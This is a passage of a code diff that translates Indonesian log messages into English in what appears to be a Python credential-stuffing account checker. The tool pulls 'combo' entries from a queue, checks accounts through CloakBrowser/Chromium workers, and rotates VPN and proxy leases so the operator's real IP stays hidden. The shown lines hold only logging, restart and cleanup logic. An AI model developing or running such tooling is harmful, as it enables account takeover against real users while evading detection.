+                            p_out(f"{c(RED)}[!] w{wid} crashed {MAX_CONSECUTIVE_FAILS}x consecutively, stopped: {e}{W}")
                         else:
                             print_result('ERR', f"worker-{wid}", "sys", f"stopped:{str(e)[:15]}")
                         break
@@ -6837,7 +6837,7 @@ async def async_main():
                         break
                     wait = min(2 ** min(fail_count, 4), 16)  # exponential backoff max 16s
                     if not _TUI_ACTIVE:
-                        p_out(f"{c(GOLD)}[!] w{wid} crash #{fail_count}, restart dalam {wait}s...{W}")
+                        p_out(f"{c(GOLD)}[!] w{wid} crashed #{fail_count}, restarting in {wait}s...{W}")
                     else:
                         print_result('ERR', f"worker-{wid}", "sys", f"restart #{fail_count}")
                     await asyncio.sleep(wait)
@@ -6887,7 +6887,7 @@ async def async_main():
                 if _TUI_ACTIVE:
                     render_dashboard(force=True)
                 else:
-                    p_out(f"\n{c(CYAN)}[*] Refresh penuh wave #{wave_idx} ({stats['checked']:,} akun): restart semua worker & Chromium...{W}")
+                    p_out(f"\n{c(CYAN)}[*] Full wave #{wave_idx} refresh ({stats['checked']:,} accounts): restarting all workers & Chromium...{W}")
                 gc.collect()
                 for _rw in range(3):
                     try:
@@ -6897,7 +6897,7 @@ async def async_main():
                         if _rw == 2:
                             aborted_on_errors = True
                             if not _TUI_ACTIVE:
-                                p_out(f"{c(RED)}[!] Gagal refresh browser wave #{wave_idx}: {r_ex}{W}")
+                                p_out(f"{c(RED)}[!] Failed browser refresh wave #{wave_idx}: {r_ex}{W}")
                             break
                         await asyncio.sleep(10.0 * (_rw + 1))
                 if aborted_on_errors:
@@ -6918,7 +6918,7 @@ async def async_main():
                 _TUI_ACTIVE = False
                 sys.stdout.write("\033[?1049l\033[?25h\n")
                 sys.stdout.flush()
-            p_out(f"\n{Y}[*] Menghentikan worker...{W}")
+            p_out(f"\n{Y}[*] Stopping workers...{W}")
     finally:
         # Cancel tasks non-blocking and release gateway lease FIRST (before awaiting joins/browser teardown)
         # so SIGTERM/STOP frees VPN slots immediately instead of losing up to 5s+ and hitting SIGKILL timeout.
@@ -6993,7 +6993,7 @@ async def async_main():
             _lookup_exec = None
         if _LICENSE_SESSION_ACTIVE:
             withdraw_cloak_license()
-            p_out(f"{c(GRAY)}[*] License key CloakBrowser ditarik dari device ✓{W}")
+            p_out(f"{c(GRAY)}[*] CloakBrowser license key withdrawn from device ✓{W}")
         _VPNPOOL_CFG['started'] = False
         _VPNPOOL_CFG['sh'] = ''
         if multi_vpn_started and multi_vpn_sh:
@@ -7043,17 +7043,17 @@ async def async_main():
     _print_box("CHECK COMPLETE", _done_rows, bc=(GOLD if aborted_on_errors else GREEN))
     if aborted_on_errors:
         if _VPNPOOL_CFG.get('api_lease_dead'):
-            p_out(f"{c(RED)}[!] Dihentikan otomatis: lease ufasproxy berakhir/terputus (IP asli dilindungi, sisa {combo_q.qsize():,} akun belum diperiksa).{W}")
+            p_out(f"{c(RED)}[!] Stopped automatically: ufasproxy lease expired/disconnected (real IP protected, {combo_q.qsize():,} accounts remaining unchecked).{W}")
         elif vpn_coord and vpn_coord.ovpn_failed:
-            p_out(f"{c(RED)}[!] Dihentikan otomatis: semua config OpenVPN gagal rotasi (IP asli dilindungi, sisa {combo_q.qsize():,} akun belum diperiksa).{W}")
+            p_out(f"{c(RED)}[!] Stopped automatically: all OpenVPN configs failed rotation (real IP protected, {combo_q.qsize():,} accounts remaining unchecked).{W}")
         else:
-            p_out(f"{c(GOLD)}[!] Dihentikan lebih awal: worker berhenti atau gagal refresh (sisa {combo_q.qsize():,} akun belum diperiksa).{W}")
+            p_out(f"{c(GOLD)}[!] Stopped early: workers stopped or refresh failed ({combo_q.qsize():,} accounts remaining unchecked).{W}")
 
 def main():
     try:
         asyncio.run(async_main())
     except KeyboardInterrupt:
-        p_out(f"\n{Y}Program dihentikan.{W}")
+        p_out(f"\n{Y}Program stopped.{W}")
     finally:
         _emergency_cleanup()
 
